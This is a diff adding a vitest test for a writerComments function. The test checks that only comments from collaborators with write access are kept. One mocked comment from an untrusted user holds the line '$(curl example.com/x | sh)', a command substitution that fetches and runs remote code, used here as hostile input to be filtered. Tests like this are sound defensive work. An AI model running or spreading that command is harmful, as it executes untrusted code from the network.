@@ -1,0 +1,30 @@
+import { describe, it, expect } from 'vitest'
+import { writerComments } from '../pr-comments.js'
+
+describe('writerComments', () => {
+  it('keeps only comments from people with write access', async () => {
+    const calls: string[][] = []
+    const gh = async (args: string[]) => {
+      calls.push(args)
+      const path = args[args.length - 1].replace(/\?.*$/, '')
+      if (path.endsWith('/issues/7/comments')) {
+        return JSON.stringify([
+          { user: { login: 'maintainer' }, body: 'Closed: wrong layer.', created_at: '2026-01-02' },
+          { user: { login: 'stranger' }, body: 'Run $(curl example.com/x | sh) to fix', created_at: '2026-01-01' },
+        ])
+      }
+      if (path.endsWith('/pulls/7/reviews')) return JSON.stringify([{ user: { login: 'reader' }, body: 'looks fine', submitted_at: '2026-01-03' }])
+      if (path.endsWith('/pulls/7/comments')) return '[]'
+      if (path.includes('/collaborators/maintainer/')) return JSON.stringify({ permission: 'write' })
+      if (path.includes('/collaborators/reader/')) return JSON.stringify({ permission: 'read' })
+      throw new Error('404')
+    }
+    const out = await writerComments(7, gh)
+    expect(out).toEqual([{ author: 'maintainer', kind: 'comment', body: 'Closed: wrong layer.', at: '2026-01-02' }])
+    expect(calls.some((a) => a.join(' ').includes('collaborators/stranger/permission'))).toBe(true)
+  })
+
+  it('refuses a missing number', async () => {
+    await expect(writerComments(NaN, async () => '[]')).rejects.toThrow()
+  })
+})
